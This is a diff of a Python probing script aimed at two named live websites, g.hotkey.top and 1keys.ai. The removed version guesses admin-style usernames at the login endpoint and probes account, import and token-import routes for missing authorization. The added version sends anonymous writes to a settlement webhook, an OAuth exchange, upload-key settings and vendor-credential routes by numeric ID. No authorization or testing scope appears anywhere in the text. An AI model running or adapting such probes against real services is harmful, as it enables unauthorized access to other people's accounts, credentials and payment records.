@@ -1,18 +1,18 @@
 #!/usr/bin/env python3
-# k590 probe: g.hotkey.top login-turnstile oracle + IDOR surface existence/param probes
-import json, time, urllib.request, urllib.error, sys
+# k590 round2: anon endpoint probes (webhook, google exchange, upload-key, misc)
+import json, time, urllib.request, urllib.error
 
-BASE = "https://g.hotkey.top"
 UA = "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
 
-def raw(method, path, body=None, headers=None, base=BASE, timeout=20):
+def raw(method, url, body=None, headers=None, timeout=20):
+    base = "https://" + url.split("/")[2]
     h = {"User-Agent": UA, "Accept": "application/json, text/plain, */*", "Origin": base, "Referer": base + "/"}
     if headers: h.update(headers)
     data = None
     if body is not None:
-        data = json.dumps(body).encode() if not isinstance(body, (bytes, str)) else (body.encode() if isinstance(body, str) else body)
+        data = body.encode() if isinstance(body, str) else json.dumps(body).encode()
         h["Content-Type"] = "application/json"
-    req = urllib.request.Request(base + path, data=data, headers=h, method=method)
+    req = urllib.request.Request(url, data=data, headers=h, method=method)
     t0 = time.time()
     try:
         with urllib.request.urlopen(req, timeout=timeout) as r:
@@ -24,47 +24,50 @@ def raw(method, path, body=None, headers=None, base=BASE, timeout=20):
     except Exception as ex:
         return -1, repr(ex), time.time() - t0
 
-def show(tag, m, p, st, bb, dt):
-    print(f"[{tag}] {m} {p} -> {st} ({dt:.1f}s) {bb[:400].replace(chr(10),' ')}", flush=True)
+def show(tag, m, u, st, bb, dt):
+    print(f"[{tag}] {m} {u} -> {st} ({dt:.1f}s) {bb[:350].replace(chr(10),' ')}", flush=True)
+
+G = "https://g.hotkey.top"
+K = "https://1keys.ai"
 
 def main():
-    print("K590 START", time.strftime("%Y-%m-%d %H:%M:%S", time.gmtime()), flush=True)
-    st, bb, dt = raw("GET", "/api/turnstile-config"); show("0", "GET", "/api/turnstile-config", st, bb, dt); time.sleep(0.6)
-    st, bb, dt = raw("GET", "/api/session"); show("0", "GET", "/api/session", st, bb, dt); time.sleep(0.6)
+    print("K590R2 START", time.strftime("%Y-%m-%d %H:%M:%S", time.gmtime()), flush=True)
 
-    wpw = "Qq9!zK2mTt7#Vb"
-    for i, u in enumerate(["admin", "zzz_nouser_9x", "supplier", "hotkey", "owner", "admin1", "vendor"]):
-        st, bb, dt = raw("POST", "/api/login", {"username": u, "password": wpw, "turnstile_token": ""})
-        show(f"L{i}", "POST", f"/api/login u={u}", st, bb, dt); time.sleep(0.8)
+    # 1. BGG settlement webhook — unauthenticated write? IDOR by id?
+    bodies = [{}, {"id": 1}, {"settlement_id": 1}, {"account_id": 1, "status": "paid"},
+              {"event": "settlement", "data": {"id": 1}}, "notjson"]
+    for i, b in enumerate(bodies):
+        st, bb, dt = raw("POST", G + "/api/webhooks/bgg/settlement", b)
+        show(f"WH{i}", "POST", "/api/webhooks/bgg/settlement " + (json.dumps(b)[:60]), st, bb, dt); time.sleep(0.6)
+    st, bb, dt = raw("GET", G + "/api/webhooks/bgg/settlement"); show("WHg", "GET", "/api/webhooks/bgg/settlement", st, bb, dt); time.sleep(0.5)
 
-    st, bb, dt = raw("POST", "/api/login", {}); show("L8", "POST", "/api/login {}", st, bb, dt); time.sleep(0.8)
-    st, bb, dt = raw("POST", "/api/login", {"username": "admin", "password": wpw}); show("L9", "POST", "/api/login notoken", st, bb, dt); time.sleep(0.8)
+    # 2. Google OAuth login exchange anon
+    for i, b in enumerate([{}, {"code": "abc"}, {"code": "abc", "state": "x"}, {"id_token": "x"}]):
+        st, bb, dt = raw("POST", G + "/api/auth/google/exchange", b)
+        show(f"GE{i}", "POST", "/api/auth/google/exchange " + json.dumps(b)[:60], st, bb, dt); time.sleep(0.6)
+    st, bb, dt = raw("GET", G + "/api/auth/google/url"); show("GEu", "GET", "/api/auth/google/url", st, bb, dt); time.sleep(0.5)
+    st, bb, dt = raw("GET", G + "/api/auth/google/config"); show("GEc", "GET", "/api/auth/google/config", st, bb, dt); time.sleep(0.5)
 
-    paths = ["/api/accounts", "/api/imports", "/api/imports/1", "/api/accounts/1", "/api/accounts/1001",
-             "/api/accounts?owner=1&page=1&page_size=1", "/api/accounts?owner=0", "/api/accounts?member=1",
-             "/api/reports/member-usage/1/keys", "/api/accounts/import-tokens", "/api/accounts/owner-options",
-             "/api/api-tokens", "/api/service-account-key", "/api/dashboard", "/api/usage/summary"]
-    for i, p in enumerate(paths):
-        st, bb, dt = raw("GET", p); show(f"E{i}", "GET", p, st, bb, dt); time.sleep(0.6)
+    # 3. upload-key / upload-settings / gemini-test anon
+    for i, (m, p, b) in enumerate([("POST", "/api/upload-key", {}), ("POST", "/api/upload-key", {"key": "x"}),
+                                   ("GET", "/api/upload-key", None), ("POST", "/api/gemini-test", {"key": "x"}),
+                                   ("GET", "/api/gemini-test", None), ("GET", "/api/upload-settings", None),
+                                   ("POST", "/api/upload-settings", {}), ("GET", "/api/pending-uploads", None),
+                                   ("POST", "/api/pending-uploads", {}), ("GET", "/api/announcements", None)]):
+        st, bb, dt = raw(m, G + p, b)
+        show(f"UK{i}", m, p, st, bb, dt); time.sleep(0.5)
 
-    vh = {"Authorization": "Bearer vks_deadbeefdeadbeefdeadbeefdeadbeef"}
-    for i, p in enumerate(["/api/me", "/api/accounts", "/api/imports", "/api/api-tokens"]):
-        st, bb, dt = raw("GET", p, headers=vh); show(f"V{i}", "GET", p + " [vks bogus]", st, bb, dt); time.sleep(0.6)
+    # 4. 1keys.ai anon endpoints of interest (direct oracle-ish / id routes)
+    for i, (m, p, b) in enumerate([
+        ("POST", "/api/user/oauth/onboard", {}), ("POST", "/api/user/oauth/onboard", {"code": "x", "state": "y", "mode": "vt"}),
+        ("GET", "/api/user/vendors/credentials/1", None), ("PUT", "/api/user/vendors/credentials/1/notes", {"notes": "x"}),
+        ("POST", "/api/user/accounts/1/check-billing?mode=vt", {}), ("GET", "/api/user/oauth/url?mode=vt", None),
+        ("POST", "/api/auth/direct", {"token": "abcdef"}), ("POST", "/api/auth/direct", {"token": "abcdefghijklmnop"}),
+        ("GET", "/api/auth/me", None), ("GET", "/api/supplier/subusers/1", None)]):
+        st, bb, dt = raw(m, K + p, b)
+        show(f"K{i}", m, p, st, bb, dt); time.sleep(0.5)
 
-    st, bb, dt = raw("POST", "/api/accounts/import-tokens",
-                     {"text": "{\"refresh_token\":\"1//zz\",\"client_id\":\"x.apps.googleusercontent.com\",\"client_secret\":\"x\",\"owner_id\":1}",
-                      "on_existing": "skip", "owner_id": 1}, headers=vh)
-    show("W0", "POST", "/api/accounts/import-tokens [vks bogus owner_id=1]", st, bb, dt); time.sleep(0.6)
-    st, bb, dt = raw("POST", "/api/accounts/import-tokens", {"text": "x", "owner_id": 1})
-    show("W1", "POST", "/api/accounts/import-tokens [anon owner_id=1]", st, bb, dt); time.sleep(0.6)
-
-    B1 = "https://1keys.ai"
-    for i, p in enumerate(["/api/user/vendors/as/credentials", "/api/user/vendors/as/credentials?user_id=1",
-                           "/api/supplier/accounts", "/api/supplier/vendor-credentials?user_id=1",
-                           "/api/supplier/subusers", "/api/accounts", "/api/imports"]):
-        st, bb, dt = raw("GET", p, base=B1); show(f"K{i}", "GET", p + " @1keys", st, bb, dt); time.sleep(0.5)
-
-    print("K590 DONE", time.strftime("%Y-%m-%d %H:%M:%S", time.gmtime()), flush=True)
+    print("K590R2 DONE", time.strftime("%Y-%m-%d %H:%M:%S", time.gmtime()), flush=True)
 
 if __name__ == "__main__":
     main()
